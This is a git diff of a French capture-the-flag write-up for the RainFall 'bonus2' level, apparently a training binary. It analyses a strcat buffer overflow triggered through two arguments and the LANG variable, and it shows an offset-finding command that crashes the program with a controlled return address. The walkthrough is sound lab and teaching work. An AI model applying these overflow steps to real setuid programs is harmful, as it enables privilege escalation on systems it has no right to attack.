@@ -1,10 +1,31 @@
+# BONUS2
+
+`bonus2` est un programme SUID appartenant à `bonus3`.
 
 ``` bash
-bonus2@RainFall:~$ ./bonus2 aaaa
-bonus2@RainFall:~$ ./bonus2 aaaa bbbb
-Hello aaaa
+bonus2@RainFall:~$ ls -la
+total 17
+dr-xr-x---+ 1 bonus2 bonus2   80 Mar  6  2016 .
+dr-x--x--x  1 root   root    340 Sep 23  2015 ..
+-rw-r--r--  1 bonus2 bonus2  220 Apr  3  2012 .bash_logout
+-rw-r--r--  1 bonus2 bonus2 3530 Sep 23  2015 .bashrc
+-rw-r--r--+ 1 bonus2 bonus2   65 Sep 23  2015 .pass
+-rw-r--r--  1 bonus2 bonus2  675 Apr  3  2012 .profile
+-rwsr-s---+ 1 bonus3 users  5664 Mar  6  2016 bonus2
 ```
 
+## Analyse
+
+Le programme attend exactement deux arguments :
+
+``` bash
+   0x08048538 <+15>:	cmp    DWORD PTR [ebp+0x8],0x3
+   0x0804853c <+19>:	je     0x8048548 <main+31>
+```
+
+`argv[1]` est copié avec `strncpy()` sur 40 octets dans un buffer local, puis `argv[2]' est copié juste à la suite sur 32 octets, formant un buffer combiné de 76 octets.
+
+Le programme regarde ensuite la variable d'environnement `LANG`.
 
 ``` bash
 bonus2@RainFall:~$ ltrace ./bonus2 aaaaaaaaaaaa bbbbbbbbbb
@@ -18,8 +39,60 @@ strcat("Hello ", "aaaaaaaaaaaa")                                          = "Hel
 puts("Hello aaaaaaaaaaaa"Hello aaaaaaaaaaaa
 )                                                = 19
 +++ exited (status 19) +++
-
 ```
+
+`memcmp` compare les deux premiers octets de la variable d'environnement pour mettre à jour la globale `language` à 0, si elle correspond à "en", 1 à "fi" ou 2 si elle correspond à "nl".
+
+``` c
+if (memcmp(lang_env, "fi", 2) == 0)
+   language = 1;
+else if (memcmp(lang_env, "nl", 2) == 0)
+   language = 2;
+```
+
+Le buffer combiné (76 octets) est ensuite copié sur la pile et `greetuser()` est appelé.
+
+``` bash
+bonus2@RainFall:~$ ./bonus2 aaaa bbbb
+Hello aaaa
+```
+
+Dans `greetuser()`, selon la valeur de `language`, un préfixe de salutation est copié dans un buffer local de 72 octets (`ebp-0x48`).
+
+Puis:
+``` bash
+   0x0804850a <+134>:	lea    eax,[ebp+0x8]
+   0x0804850d <+137>:	mov    DWORD PTR [esp+0x4],eax
+   0x08048511 <+141>:	lea    eax,[ebp-0x48]
+   0x08048514 <+144>:	mov    DWORD PTR [esp],eax
+   0x08048517 <+147>:	call   0x8048370 <strcat@plt>   
+   0x0804851c <+152>:	lea    eax,[ebp-0x48]
+   0x0804851f <+155>:	mov    DWORD PTR [esp],eax
+   0x08048522 <+158>:	call   0x8048390 <puts@plt>  
+```
+
+Le `strcat()` colle `argv[1]` + `argv[2]` (76 octets) à la suite du préfixe, dans un buffer de 72 octets, sans aucune vérification de taille.
+
+Cela permet d'écraser le `saved ebp` et l'adresse de retour de `greetuser()`
+
+
+## Recherche de l'offset
+
+Il faut d'abord fixer la langue sur `fi`.
+
+En pratique, pour contrôler précisément l'écrasement, il vaut mieux remplir complètement argv[1] (40 octets) et placer dans argv[2] un remplissage suivi de l'adresse de retour recherchée, en ajustant la position par tâtonnement :
+
+En envoyant des blocs de lettres différentes dans `argv[1]` et `argv[2]`, on repère l'emplacement des octets qui écrasent `eip`:
+
+``` bash
+./bonus2 $(python2 -c 'import sys; sys.stdout.write("A"*18 + "B"*4 + "C"*47)') aaaaaaaaaaaaaa
+```
+``` bash
+Program received signal SIGSEGV, Segmentation fault.
+0x43434242 in ?? ()
+```
+
+L'espace disponible dans `argv[1]/argv[2]` après l'offset est trop petit (47 octets)
 
 
 ``` bash
